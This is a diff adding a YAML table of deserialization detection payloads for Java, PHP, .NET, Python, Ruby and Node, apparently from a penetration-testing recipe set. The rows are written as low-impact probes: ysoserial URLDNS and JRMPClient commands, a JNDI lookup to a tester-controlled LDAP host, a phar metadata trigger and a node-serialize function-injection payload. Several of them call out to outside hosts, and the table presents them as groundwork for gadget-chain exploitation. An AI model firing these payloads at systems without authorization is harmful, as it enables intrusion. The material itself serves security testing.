@@ -1,0 +1,129 @@
+# Safe detect-before-exploit oracles per language (recipe insecure_deserialization, stage `gadget`).
+# Kind is `ladder` because the linter accepts only ladder/fingerprint/matrix/channel;
+# the rows are the gadget-chain oracles, ordered cheapest-but-safest first.
+#
+# These are the payloads that answer "is this field deserialized?" without
+# executing a command: URLDNS resolves a name, JRMPClient opens a TCP connection,
+# phar metadata fires on any file function. A working RCE chain is never the
+# detection step - it is the impact step, and it needs a restart window.
+#
+# Checked 2026-11-27.
+table: payloads/deserialization_gadgets
+class: insecure_deserialization
+kind: ladder
+checked: "2026-11-27"
+note: >-
+  Authored as the gadget-chain table; `kind` is `ladder` because the data-table
+  linter accepts only ladder/fingerprint/matrix/channel. The rows are ordered
+  detect-first: the cheap no-execution oracles come before any chain that spawns
+  a command.
+  URLDNS is the single most valuable row and the one most often skipped: it
+  proves deserialization with a DNS lookup and executes nothing. If URLDNS fires
+  the finding is already made and the gadget chain only decides impact; if it
+  does not fire, no chain will, because the sink never read the bytes.
+source: "https://github.com/frohoff/ysoserial (URLDNS, JRMPClient, JRMPListener); https://www.php.net/manual/en/phar.using.object.php; https://www.php.net/manual/en/function.unserialize.php; https://github.com/pwntester/ysoserial.net; https://docs.python.org/3/library/pickle.html; https://docs.ruby-lang.org/en/master/Marshal.html"
+rows:
+  - id: java-urldns
+    when: "language == java"
+    do: "java -jar ysoserial.jar URLDNS \"http://<token>.oast.example/\" | base64 -w0, placed in the cookie or body field that carried ac ed 00 05"
+    oracle: "a single DNS lookup at the listener with <token>.oast.example in the query name; NO code execution"
+    control: "a random base64 blob in the same field produces no lookup, proving the field is actually deserialized rather than merely accepted"
+    proves: "the field deserializes attacker bytes - the class gate for every later Java gadget row"
+    source: "https://github.com/frohoff/ysoserial (URLDNS payload, HashMap to URL.hashCode to DNS)"
+    checked: "2026-11-27"
+  - id: java-jrmp-client
+    when: "language == java and egress == allowed"
+    do: "ysoserial JRMPClient \"<your-host>:1099\" in the field, with ysoserial JRMPListener 1099 running"
+    oracle: "an inbound TCP connection to 1099 from the target's address, logged by JRMPListener"
+    control: "the same field with a URLDNS payload gives only DNS and no TCP, proving the TCP connection is the JRMP path"
+    proves: "deserialization plus outbound TCP - the precondition for a remote codebase or a second-stage gadget"
+    source: "https://github.com/frohoff/ysoserial (JRMPClient, JRMPListener in the payload list)"
+    checked: "2026-11-27"
+  - id: java-jndi-lookup-probe
+    when: "language == java and egress == allowed"
+    do: "a benign JNDI payload pointing at an LDAP listener you control: ldap://<your-host>:1389/a (do not host a factory)"
+    oracle: "an LDAP bind request from the target at your listener, with the target's address"
+    control: "the same payload with a dead LDAP port gives no connection, and URLDNS in the same field still fires, proving the sink and the network path"
+    proves: "JNDI lookup from a deserialized object; the listener must serve no code, only observe the bind"
+    source: "https://github.com/frohoff/ysoserial (JNDI-related payload families); docs/research/injection.md s6.2"
+    checked: "2026-11-27"
+  - id: php-unserialize-incomplete-class
+    when: "language == php"
+    do: "send a serialized object of a class that does not exist: O:7:\"NoSuchX\":1:{s:1:\"a\";i:1;}"
+    oracle: "the app returns 200 and the value round-trips as __PHP_Incomplete_Class, or a notice naming __PHP_Incomplete_Class"
+    control: "the same request against an endpoint that validates the value's shape returns 400, proving the endpoint does unserialize before validating"
+    proves: "the app calls unserialize() on this field at all; the class-not-found path is harmless and proves the sink"
+    source: "https://www.php.net/manual/en/function.unserialize.php"
+    checked: "2026-11-27"
+  - id: php-allowed-classes-control
+    when: "language == php and sink == unserialize"
+    do: "the same payload against an endpoint known to pass ['allowed_classes' => false]"
+    oracle: "the object becomes __PHP_Incomplete_Class and no __wakeup or __destruct runs"
+    control: "an endpoint without the option runs the class's magic method and produces its side effect, proving the option is the control"
+    proves: "the negative control for 'the sink deserializes but is hardened'; a clean result here is a kill, not a miss"
+    source: "https://www.php.net/manual/en/function.unserialize.php (allowed_classes)"
+    checked: "2026-11-27"
+  - id: php-phar-metadata-trigger
+    when: "language == php and upload == available"
+    do: "write a file whose phar metadata is a serialized object with a benign gadget (a class whose __destruct writes a marker), then reference phar://uploads/<name>/x.txt inside file_exists, getimagesize, or file_get_contents"
+    oracle: "the marker appears (file write, or an HTTP request to your listener) with NO unserialize() call in the app"
+    control: "the same reference to a non-phar upload raises a phar parse error and produces no marker, proving the metadata is what fired"
+    proves: "the upload is the injection and any file function is the sink - the modern PHP deserialization surface"
+    source: "https://www.php.net/manual/en/phar.using.object.php; https://www.php.net/manual/en/phar.fileformat.phar.php"
+    checked: "2026-11-27"
+  - id: dotnet-ysoserial-formatter-select
+    when: "language == dotnet"
+    do: "grep the captured request for __VIEWSTATE, __EVENTVALIDATION or a base64 form field, then send the ysoserial.net payload for the formatter matching that field (BinaryFormatter for AAEAAAD/////, LosFormatter for ViewState)"
+    oracle: "the formatter name appears in the payload list and the target's field name matches that formatter's expected transport"
+    control: "sending a BinaryFormatter payload to a LosFormatter field fails at the header, proving the pairing matters"
+    proves: "the formatter checklist before any .NET gadget; a BinaryFormatter-only gadget cannot fire where only LosFormatter is reachable"
+    source: "https://github.com/pwntester/ysoserial.net (Formatters list)"
+    checked: "2026-11-27"
+  - id: dotnet-viewstate-mac-differential
+    when: "language == dotnet and field == __VIEWSTATE"
+    do: "submit the ViewState unmodified, then submit it with one byte flipped"
+    oracle: "unmodified 200, flipped byte 500 with a MAC validation error - the field is deserialized but MAC-protected"
+    control: "an app with enableViewStateMac=false accepts the flipped byte and returns 200, proving the MAC is the only barrier"
+    proves: "distinguishes 'deserialization reachable but signed' from 'not deserialized'; a MAC failure is a finding about the control, not a negative"
+    source: "https://learn.microsoft.com/en-us/dotnet/api/system.web.configuration.pagessection.enableviewstatemac"
+    checked: "2026-11-27"
+  - id: python-pickle-detect-only
+    when: "language == python"
+    do: "send a pickle whose only effect is a DNS lookup: a reduce calling socket.gethostbyname for <token>.oast.example (lab-built, no shell)"
+    oracle: "a DNS hit at your listener with the token"
+    control: "a random base64 blob in the same field produces no hit, proving the field is unpickled"
+    proves: "the sink unpickles; do not escalate to os.system in a production target - pickle has no sandbox"
+    source: "https://docs.python.org/3/library/pickle.html (warning: arbitrary code execution during unpickling)"
+    checked: "2026-11-27"
+  - id: ruby-marshal-instantiate
+    when: "language == ruby"
+    do: "Marshal.load of a benign class that defines _load and writes a marker, placed in the cookie or field that carried 04 08"
+    oracle: "the marker is written or a log line records the instantiation, proving the class was loaded"
+    control: "a Marshal blob naming an undefined class raises ArgumentError: undefined class, proving Marshal.load ran on your bytes"
+    proves: "Marshal.load is reachable; there is no sandbox, so instantiation is the whole finding"
+    source: "https://docs.ruby-lang.org/en/master/Marshal.html"
+    checked: "2026-11-27"
+  - id: node-serialize-iife-detect
+    when: "language == node and parser == node_serialize"
+    do: "send {\"rce\":\"_$$ND_FUNC$$_function(){require('dns').lookup('<token>.oast.example',function(){});}()\"}"
+    oracle: "a DNS hit at your listener with the token in the name"
+    control: "the same body with the marker removed is revived as a plain string and produces no hit, proving the marker is the trigger"
+    proves: "the revive path evaluates function source; the lookup payload proves it without a shell"
+    source: "https://www.npmjs.com/package/node-serialize"
+    checked: "2026-11-27"
+  - id: jdk-serialfilter-absent
+    when: "language == java"
+    do: "after URLDNS fires, send a class that a filter would reject (org.apache.commons.collections.functors.InvokerTransformer) and read the error"
+    oracle: "InvalidClassException: filter status: REJECTED means a jdk.serialFilter is set; a successful deserialize means no filter"
+    control: "the URLDNS payload still resolves on the filtered build (URL is not on the reject list), proving the filter is selective rather than a dead sink"
+    proves: "whether the JVM runs a serialization filter at all - it is not enabled by default"
+    source: "https://docs.oracle.com/en/java/javase/17/core/serialization-filtering1.html; https://openjdk.org/jeps/290"
+    checked: "2026-11-27"
+  - id: gadget-chain-needs-version
+    when: "language == any"
+    do: "run phpggc -l or ysoserial --help and compare each chain's published version range against the fingerprinted library version before sending anything"
+    oracle: "the chain's version range includes the fingerprinted target version before you send it"
+    control: "a chain whose range excludes the target fails at the classpath check (ClassNotFoundException) while URLDNS still fires, proving the failure is the chain and not the sink"
+    proves: "the most common false negative in the class: a working sink with a chain built for the wrong version"
+    source: "https://github.com/ambionics/phpggc (-l VERSION column); https://github.com/frohoff/ysoserial (per-payload preconditions)"
+    checked: "2026-11-27"
